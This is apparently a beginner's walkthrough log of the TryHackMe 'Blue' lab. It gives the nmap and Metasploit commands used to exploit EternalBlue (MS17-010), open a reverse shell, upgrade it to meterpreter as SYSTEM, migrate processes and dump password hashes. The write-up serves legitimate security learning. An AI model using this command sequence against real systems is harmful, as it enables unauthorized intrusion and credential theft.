@@ -1,0 +1,63 @@
+TryHackMe Blue is a beginner-friendly practice room focused on exploiting a vulnerable Windows machine via the EternalBlue (MS17-010) vulnerability. EternalBlue is famous for being a leaked NSA exploit targeting Windows SMBv1 that fueled massive global cyberattacks like WannaCry and NotPetya.
+
+1.Recon 
+
+Start the Windows machine and attack machine based on Kali Linux
+
+Scan the target with nmap first scan I run with the -sV optoin to see versions on ports.  Also I use the --stats-every 15s option cuz it feels exciting to see periodic updates.  Just waiting for nmap to finish without stats updates feels like an eternaty on TryHackMe as it can take a couple minutes to finish.
+
+Second scan for vulnerabilities > nmap -sV --script vuln --stats-every 15s ip
+
+Found vulnerabity to port 445 ms17-010 (EternalBlue)
+
+2.Gain Access
+
+Start Metasploit with msfconsole
+
+Search ms17-010 
+
+Path--> exploit/windows/smb/ms17_010_eternalblue  use 0
+
+set RHOST ip
+
+TryHackMe wanted one extra step --> set payload windows/x64/shell/reverse_tcp
+
+Exploit or run <!--I use exploit because it sounds cooler -->
+
+Press enter to start DOS shell, press CTRL+Z to run shell in the background
+
+3.Escalate
+
+use post/multi/manage/shell_to_meterpreter to start meterpreter
+
+options to see requirements to run meterpreter
+
+use sessions command to see active sessions and see the background shell session
+
+set sessions 2 to setup up meterpreter session
+
+set LHOST tun0
+
+run
+
+Once the meterpreter shell conversion completes, select that session for use.
+
+seassions 2
+
+Verify that we have escalated to NT AUTHORITY\SYSTEM. 
+
+getuid
+
+Check processes with 'ps' command
+
+Migrate our session into another NT AUTHORITY\SYSTEM process
+
+migrate 432 
+
+4.Cracking
+
+In our upgraded meterpreter session run 'hashdump'
+
+This is where i ran out of time on TryHackMe's aatack machine because you only get 1 hour per day so I am going to write a second log for my next attempt. I should have more time to crack the hash with John the Ripper next session.
+
+
